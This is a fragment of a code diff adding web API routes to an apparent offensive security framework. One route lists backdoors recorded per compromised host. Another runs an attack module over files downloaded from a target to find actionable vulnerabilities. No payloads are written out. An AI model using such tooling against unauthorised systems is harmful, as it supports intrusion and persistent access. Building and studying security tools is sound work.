+            hpath = os.path.join(DEFAULT_DOWNLOAD_DIR, host_dir_name)
+            if not os.path.isdir(hpath) or host_dir_name.startswith("."):
+                continue
+            for ap in _read_host_access_points(hpath):
+                item = dict(ap)
+                item["_host"] = item.get("host") or host_dir_name
+                all_backdoors.append(item)
+
+        all_backdoors.sort(key=lambda x: x.get("timestamp", ""), reverse=True)
+        return jsonify({"backdoors": all_backdoors, "total": len(all_backdoors)})
+
+    # ---- FILE INTELLIGENCE: parse a downloaded file for references ----
+    @app.route("/api/file_intel", methods=["POST"])
+    def api_file_intel():
+        from modules.downloads import DEFAULT_DOWNLOAD_DIR
+
+        data = request.get_json(silent=True) or {}
+        file_path = (data.get("file_path") or "").strip()
+        host = (data.get("host") or "").strip()
+        port_num = int(data.get("port") or 80)
+        service = (data.get("service") or "http").strip().lower()
+
+        if not file_path:
+            return jsonify({"error": "file_path required"}), 400
+        if not host:
+            return jsonify({"error": "host required"}), 400
+        if ".." in file_path.replace("\\", "/").split("/"):
+            return jsonify({"error": "invalid file_path"}), 400
+
+        downloads_root = os.path.realpath(DEFAULT_DOWNLOAD_DIR)
+        rel = file_path.replace("\\", "/").lstrip("/")
+        if rel.startswith("downloads/"):
+            rel = rel[len("downloads/"):]
+        resolved = (
+            os.path.realpath(file_path)
+            if os.path.isabs(file_path)
+            else os.path.realpath(os.path.join(downloads_root, rel))
+        )
+        try:
+            if os.path.commonpath([downloads_root, resolved]) != downloads_root:
+                return jsonify({"error": "file_path must reside inside downloads directory"}), 400
+        except ValueError:
+            return jsonify({"error": "invalid file_path"}), 400
+
+        if not os.path.isfile(resolved):
+            return jsonify({"error": f"File not found: {file_path}"}), 404
+
+        def _work() -> None:
+            try:
+                from modules.target import TargetInfo
+                from modules.attack_config import AttackConfig
+                from modules.attacks.source_file_intelligence import run_on_file
+                target = TargetInfo(host=host, port=port_num, service=service, version="")
+                config = AttackConfig(attack_type=None, http_use_tls=(service == "https"))
+                findings = run_on_file(resolved, target, config, depth=0)
+                runner.emit(
+                    f"[file_intel] Done — {len(findings)} findings from "
+                    f"{os.path.basename(resolved)}",
+                    "success",
+                )
+                for f in findings:
+                    if hasattr(f, "is_actionable") and f.is_actionable():
+                        runner.emit(
+                            f"  ✓ [{f.severity.value}] {f.vuln_name}",
+                            "success" if "VERIFIED" in str(f.verification_status) else "warning",
+                        )
+            except Exception as exc:
+                runner.emit(f"[file_intel] Error: {exc}", "error")
+
+        runner.run_in_thread(_work, kind="file_intel")
         return jsonify({"status": "started"})
 
     return app
